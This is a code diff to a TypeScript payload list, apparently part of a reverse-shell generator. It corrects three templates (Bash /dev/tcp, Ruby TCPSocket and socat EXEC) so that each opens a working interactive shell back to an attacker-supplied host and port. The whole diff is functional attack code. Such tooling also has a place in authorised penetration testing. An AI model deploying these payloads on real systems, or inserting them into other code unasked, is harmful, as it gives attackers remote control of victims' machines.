@@ -36,7 +36,7 @@ export const PAYLOADS: Payload[] = [
     group: "reverse",
     label: "Bash read line",
     platform: "linux",
-    template: "exec 5<>/dev/tcp/{{lhost}}/{{lport}};cat <&5 | while read line; do $line 2>&5 >&5. done",
+    template: "exec 5<>/dev/tcp/{{lhost}}/{{lport}};cat <&5 | while read line; do $line 2>&5 >&5; done",
     encodable: true,
   },
   {
@@ -92,7 +92,7 @@ export const PAYLOADS: Payload[] = [
     group: "reverse",
     label: "Ruby",
     platform: "linux",
-    template: "ruby -rsocket -e'f=TCPSocket.open(\"{{lhost}}\",{{lport}}).to_i;exec sprintf(\"/bin/sh -i <&%d >&%d 2>&%d\",f,f,f)'",
+    template: "ruby -rsocket -e'f=TCPSocket.open(\"{{lhost}}\",{{lport}}).fileno;exec sprintf(\"/bin/sh -i <&%d >&%d 2>&%d\",f,f,f)'",
     encodable: true,
   },
   {
@@ -116,7 +116,7 @@ export const PAYLOADS: Payload[] = [
     group: "reverse",
     label: "socat",
     platform: "linux",
-    template: "socat TCP:{{lhost}}:{{lport}} EXEC:`/bin/bash`,pty,stderr,setsid, sigint,sane",
+    template: "socat TCP:{{lhost}}:{{lport}} EXEC:'bash -li',pty,stderr,setsid,sigint,sane",
     encodable: true,
   },
   {
